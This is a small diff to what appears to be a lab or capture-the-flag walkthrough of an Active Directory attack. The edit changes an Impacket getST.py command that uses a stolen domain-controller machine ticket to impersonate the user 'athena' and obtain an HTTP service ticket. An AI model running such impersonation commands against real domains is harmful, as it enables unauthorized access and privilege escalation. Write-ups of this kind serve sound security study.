@@ -259,7 +259,7 @@ Now i have NT hash and a TGT for the `dc01$` account
 ```python
 ❯❯❯ export KRB5CCNAME=dc01.ccache 
 
-❯❯❯ getST.py -impersonate athena -dc-ip 10.1.224.2 -k -no-pass 'millennium.corp/DC01$' -self -altservice HTTP/DC01.MILLENNIUM.CORP
+❯❯❯ getST.py -impersonate athena -dc-ip 10.1.224.2 -k -no-pass 'MILLENNIUM.CORP/DC01$' -self -altservice HTTP/DC01.MILLENNIUM.CORP
 Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies 
 
 [*] Impersonating athena
